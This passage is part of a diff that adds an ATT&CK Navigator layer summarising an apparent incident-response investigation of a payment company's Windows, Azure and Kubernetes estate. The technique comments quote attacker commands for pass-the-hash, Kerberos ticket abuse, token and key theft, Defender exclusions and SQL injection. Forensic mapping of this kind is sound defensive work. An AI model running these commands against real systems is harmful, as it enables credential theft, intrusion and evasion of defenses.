+      "comment": "[corr] File and Directory Permissions Modification. `icacls C:\\Temp\\artx /grant 'Everyone:(OI)(CI)(RX)'` + `net share artx=C:\\Temp\\artx /grant:Everyone,READ` on dc01; `chmod 755 /tmp/hj/app` on lnx01 (`DF-33`, `DF-46`; F5/F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1482",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Domain Trust Discovery. `ld.py` `trustedDomain` filter; `nltest` DCLOOKUP (`NF-05`, `DF-43`, `DF-49`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1505.003",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Server Software Component: Web Shell. ASPX/ASHX shells (`f/put/sh/srv/e/r/g/s/y.ASHX`) in `uploads/kyc/CUS-777777/`; host-resident HTTP backdoor `/tmp/up.py:9911` on lnx01 (`NF-02`, `DF-10`, `DF-20`; F1/F2).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1525",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Implant Internal Image. Poisoned `settlement-engine:1.4.0` replacing `app/settle.py` with `HIJACK-MARKER` v1/v2 (steals `/keys/*`, env, SA token) (`DF-28`, `DF-32`, `DF-33`; F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1526",
+      "tactic": "discovery",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Cloud Service Discovery. 4,377 `GET /servicePrincipals`, `/applications`, `roleManagement/…/estimateAccess`, `appRoleAssignedTo` (`DF-54`; F25/F27).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1528",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Steal Application Access Token. Deployment kubeconfig `deployer-token`; SP secret; IMDS token; app token minted from the added credential (`DF-53`; F3/F5).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1530",
+      "tactic": "collection",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Data from Cloud Storage Object. Six backup blobs pulled from `stmizanbackups` `nightly/` via SAS token (F26).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1539",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Steal Web Session Cookie. Edge `Cookies` exfiltrated (F14).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1550",
+      "tactic": "lateral-movement",
+      "score": 50,
+      "color": "#d9b400",
+      "comment": "[att] Use Alternate Authentication Material. Kubeconfig client-cert/`k.haddad` material staged and used (k8s API connect **failed** `code=000`) (`DF-55`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "att"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1550.002",
+      "tactic": "lateral-movement",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Use Alternate Authentication Material: Pass the Hash. `sekurlsa::pth /user:adm.r.cruz /ntlm:05ad5572…` (F5).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1550.003",
+      "tactic": "lateral-movement",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Use Alternate Authentication Material: Pass the Ticket. `Rubeus ptt /ticket:adm.kirbi` on ca01/dc01, ending in a live `adm.r.cruz` TGT (`DF-42`, `DF-47`; F4/F20).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1552.001",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Unsecured Credentials: Credentials In Files. `findstr \"MizanPay-Deploy\"` in configs; world-readable kubeconfig read (mode 0644); `helpdesk.temp` password in cleartext in AD `Description` (`DF-04`, `DF-11`; F3/F5/F11).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1552.004",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Unsecured Credentials: Private Keys. `settlement-ad` key read via `cat /keys/*`; PFX `ad4.pfx`; bank SFTP + payment-signing keys (`DF-05`; F3/F4).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1552.005",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Unsecured Credentials: Cloud Instance Metadata API. IMDS token retrieval from cloud VMs; SA-token/IMDS abuse (`DF-27`, `DF-28`; F3/F5).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1552.007",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Unsecured Credentials: Container API. Kubelet `/run` exec; `cat /var/run/secrets/kubernetes.io/serviceaccount/token`; cluster secret dumps (`DF-03`, `DF-05`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1553.004",
+      "tactic": "privilege-escalation",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Subvert Trust Controls: Install Root Certificate. ESC1 certificate imported to enable PKINIT certificate logon (`DF-47`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1555.003",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Credentials from Web Browsers. Edge `Login Data`/`Cookies`/`Web Data` copied from ws02/ws03/ws05–07 and uploaded via `put.ASHX` (F14; C-25).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1555.004",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Credentials from Password Stores. `AppData\\{Local,Roaming}\\Microsoft\\Credentials`, `Vault`, and DPAPI `Microsoft\\Protect\\<SID>` master keys copied (F14).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1556",
+      "tactic": "defense-evasion",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Modify Authentication Process. AD CS template abuse (ESC1 `MizanVPNUser`) + PKINIT certificate logon (`DF-47`; F4).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1556",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Modify Authentication Process. AD CS template abuse (ESC1 `MizanVPNUser`) + PKINIT certificate logon (`DF-47`; F4).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1556.007",
+      "tactic": "defense-evasion",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Modify Authentication Process: Hybrid Identity. AAD Connect Provisioning Agent (gMSA `pGMSA_59e1fd0b$`) controlled + `AZUREADSSOACC$`/`AADInternals` probed on dc01 (`DF-49`, `DF-53`). `[corr/att]`",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1556.007",
+      "tactic": "persistence",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Modify Authentication Process: Hybrid Identity. AAD Connect Provisioning Agent (gMSA `pGMSA_59e1fd0b$`) controlled + `AZUREADSSOACC$`/`AADInternals` probed on dc01 (`DF-49`, `DF-53`). `[corr/att]`",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1558",
+      "tactic": "credential-access",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Steal or Forge Kerberos Tickets. `Rubeus asktgt/asktgs`, PKINIT TGT; `adm.kirbi` imported as SYSTEM (`DF-41`, `DF-42`; F4/F20).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1558.001",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Steal or Forge Kerberos Tickets: Golden Ticket. `krbtgt` keys obtained via **local DCSync** on dc01 → golden-ticket capability (`DF-42`, `DF-48`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1558.003",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Steal or Forge Kerberos Tickets: Kerberoasting. `Rubeus kerberoast` (F4).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1558.004",
+      "tactic": "credential-access",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Steal or Forge Kerberos Tickets: AS-REP Roasting. `Rubeus asreproast` (F4).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1560",
+      "tactic": "collection",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Archive Collected Data. `Compress-Archive` of `kyc`/`exports` + `C:\\CorpData\\*` + `mizanpay-config-backup-20251205.zip` into `C:\\Temp\\artex_stage` (F8/F12).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1560.001",
+      "tactic": "collection",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Archive Collected Data: Archive via Utility. `loot.zip` (2,462,555 B) built on fs01; `tar`+`base64`+`split` archive on lnx01 (`DF-02`, `DF-52`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1562.001",
+      "tactic": "defense-evasion",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Impair Defenses: Disable or Modify Tools. `Add-MpPreference -ExclusionPath 'C:\\Temp'` / `-ExclusionProcess mk*.exe`; ASR left in **AUDIT**; MPLog shows `mk.exe` detected but not blocked (F12/F13/F17).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1564.003",
+      "tactic": "defense-evasion",
+      "score": 25,
+      "color": "#8fbf5f",
+      "comment": "[infer] Hide Artifacts: Hidden Window. `powershell -nop -w hidden` strings resident in host memory (`MF-17`) — suspected.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "infer"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1565.001",
+      "tactic": "impact",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Data Manipulation: Stored Data Manipulation. SQLi `UPDATE admin_users SET role='admin'`; `DELETE FROM artex_out` (F1/F23).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1567",
+      "tactic": "exfiltration",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Exfiltration Over Web Service. Staged k8s secrets + browser/DPAPI loot via `put.ASHX`; C2 upload API (`script3`) (F8/F14).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1567.002",
+      "tactic": "exfiltration",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Exfiltration Over Web Service: Exfiltration to Cloud Storage. SAS-based `GetBlob` pull of six backups to attacker control (F26).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1570",
+      "tactic": "lateral-movement",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Lateral Tool Transfer. Remote tool-transfer / “Remote exfiltration activity” MDE detections on web01/lnx01 (F13).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1571",
+      "tactic": "command-and-control",
+      "score": 50,
+      "color": "#d9b400",
+      "comment": "[att] Non-Standard Port. Repeated unanswered SYNs to C2 on non-standard ports (8800/8899/8787/8788); SNI C2 (`NF-13`, `DF-38`).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "att"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1583.003",
+      "tactic": "reconnaissance",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Acquire Infrastructure: Virtual Private Server. C2 hosted on public VPS `37.27.52.19` = `artex.agenticir.si`, with a linked Tailscale node `artex.tail8bbedf.ts.net` (`NF-12`; C-04).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1595",
+      "tactic": "reconnaissance",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Active Scanning. 84,668 requests to `/admin/Default.aspx` via the App Gateway; kubelet `10250` port sweep and `/dev/tcp` checks from lnx01 (`NF-01`, `NF-04`; F1/F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1608",
+      "tactic": "resource-development",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Stage Capabilities. Built and pushed a poisoned production image (registry tag re-point of `mizan/settlement-engine:1.4.0`) to stage the credential-stealing implant (`DF-32`; F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1609",
+      "tactic": "execution",
+      "score": 75,
+      "color": "#c76a21",
+      "comment": "[obs] Container Administration Command. Kubelet `/run/…?cmd=` exec into pods on k8s02 (`DF-03`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "obs"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1610",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Deploy Container. Rogue pod `pentest-hijack-check` created in the `payments` namespace via the stolen cluster token (probe/recon), then deleted (`DF-06`, `DF-16`, `DF-32`; `NF-06`, `NF-10`; F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1610",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Deploy Container. Rogue pod `pentest-hijack-check` created in the `payments` namespace via the stolen cluster token (probe/recon), then deleted (`DF-06`, `DF-16`, `DF-32`; `NF-06`, `NF-10`; F22).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1613",
+      "tactic": "discovery",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Container and Resource Discovery. `kubectl get ns/pods/nodes -o wide`, `auth can-i --list`; kubelet `/pods` polling (`NF-04`, `NF-10`, `DF-03`; F3).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1649",
+      "tactic": "persistence",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Steal or Forge Authentication Certificates. AD CS **ESC1** cert for `CN=adm.r.cruz` (CA requests #11/#12) → PKINIT TGT (`NF-07`, `DF-44`, `DF-47`; F4/F18/F20).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1649",
+      "tactic": "privilege-escalation",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Steal or Forge Authentication Certificates. AD CS **ESC1** cert for `CN=adm.r.cruz` (CA requests #11/#12) → PKINIT TGT (`NF-07`, `DF-44`, `DF-47`; F4/F18/F20).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1651",
+      "tactic": "execution",
+      "score": 100,
+      "color": "#a12c2c",
+      "comment": "[corr] Cloud Administration Command. Azure VM **Run Command** — 1,646 operations by SP `MizanPay-Deploy`; 690 recovered script bodies (`DF-43`, `DF-46`, `DF-51`; F5/F12/F24).",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "confidence",
+          "value": "corr"
+        }
+      ],
+      "links": [],
+      "showSubtechniques": true
+    }
+  ],
+  "gradient": {
+    "colors": [
+      "#8b8b8b",
+      "#8fbf5f",
+      "#d9b400",
+      "#c76a21",
+      "#a12c2c"
+    ],
+    "minValue": 0,
+    "maxValue": 100
+  },
+  "legendItems": [
+    {
+      "label": "Corroborated (≥2 sources)",
+      "color": "#a12c2c"
+    },
+    {
+      "label": "Directly observed",
+      "color": "#c76a21"
+    },
+    {
+      "label": "Attempted / failed / unconfirmed",
+      "color": "#d9b400"
+    },
+    {
+      "label": "Inference / tooling presence only",
+      "color": "#8fbf5f"
+    },
+    {
+      "label": "Negative / benign (not attacker use)",
+      "color": "#8b8b8b"
+    }
+  ],
+  "metadata": [
+    {
+      "name": "case",
+      "value": "AIR-DS-2026-001"
+    },
+    {
+      "name": "generated",
+      "value": "2026-12-18T21:48:47Z"
+    },
+    {
+      "name": "source",
+      "value": "ttps.md"
+    }
+  ],
+  "links": [],
+  "showTacticRowBackground": true,
+  "tacticRowBackground": "#dddddd",
+  "selectTechniquesAcrossTactics": true,
+  "selectSubtechniquesWithParent": false,
+  "selectVisibleTechniques": false
+}
